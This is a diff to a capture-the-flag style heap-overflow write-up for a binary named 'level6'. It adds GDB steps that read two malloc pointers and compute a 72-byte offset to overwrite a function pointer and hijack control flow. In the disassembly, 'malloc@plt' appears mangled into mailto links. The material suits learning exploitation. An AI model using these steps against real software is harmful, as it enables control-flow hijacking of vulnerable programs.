@@ -102,13 +102,53 @@ To hijack control flow when the binary invokes the function pointer `call *%eax`
 \x54\x84\x04\x08
 ```
 
-## Step 3 – Determine Buffer Distance
+## Step 3 – Determine Buffer Distance with GDB
 
-The exact distance between the start of the user-controlled buffer and the target function pointer must be calculated. While the requested allocation size is 64 bytes, heap managers typically include chunk metadata and alignment padding.
+To find the exact distance between the start of your buffer and the function pointer, you can inspect the heap layout dynamically using GDB.
 
-The payload reveals the necessary offset required to hit the target structure is `72 bytes`.
+Looking at the disassembly of main, we see where both blocks are allocated and where their addresses are saved onto the stack:
 
-Why the offset is 72: Although `malloc(0x40)` requests exactly 64 bytes of space, the underlying heap allocator structures chunks in multiples of 8 or 16 bytes to align memory lines and includes an overhead header. Testing confirms that 72 characters of padding are required to bridge the gap completely, meaning the 73rd byte begins overwriting the target function pointer directly.
+```bash
+804848c:	e8 bf fe ff ff       	call   8048350 [malloc@plt](mailto:malloc@plt)
+8048491:	89 44 24 1c          	mov    %eax,0x1c(%esp)   ; Stores first malloc pointer (d)
+...
+804849c:	e8 af fe ff ff       	call   8048350 [malloc@plt](mailto:malloc@plt)
+80484a1:	89 44 24 18          	mov    %eax,0x18(%esp)   ; Stores second malloc pointer (f)
+80484a5:	ba 68 84 04 08       	mov    $0x8048468,%edx   ; Next instruction
+```
+
+Use GDB to determine buffer distance:
+
+```bash
+gdb -q ./level6
+```
+
+Note on -q: The -q or --quiet flag suppresses the large introductory copyright, license, and version text that GDB prints by default when it launches. This keeps your terminal clean and lets you focus strictly on debugging.
+
+To examine the memory immediately after both heap blocks have been allocated, we set a breakpoint at `*0x080484a5`:
+
+```bash
+(gdb) break *0x080484a5
+(gdb) run
+```
+
+Because the binary does not contain debugging symbols, commands like print d will fail. Instead, read the raw values directly from the stack slots `(0x1c and 0x18)` where they were stored:
+
+```bash
+(gdb) x/x $esp+0x1c
+0xbffff7dc:	0x0804a008
+(gdb) x/x $esp+0x18
+0xbffff7d8:	0x0804a050
+```
+
+Now, calculate the distance between the two heap locations by subtracting the start of the data buffer from the start of the function pointer structure:
+
+```bash
+(gdb) print 0x0804a050 - 0x0804a008
+$1 = 72
+```
+
+Why the offset is 72: Although malloc(0x40) requests exactly 64 bytes of space, the underlying heap allocator structures chunks in multiples of 8 or 16 bytes to align memory lines and includes an overhead header. GDB confirms that 72 characters of padding are required to bridge the gap completely, meaning the 73rd byte begins overwriting the target function pointer directly.
 
 ## Step 4 – Analyze Write Strategy
 
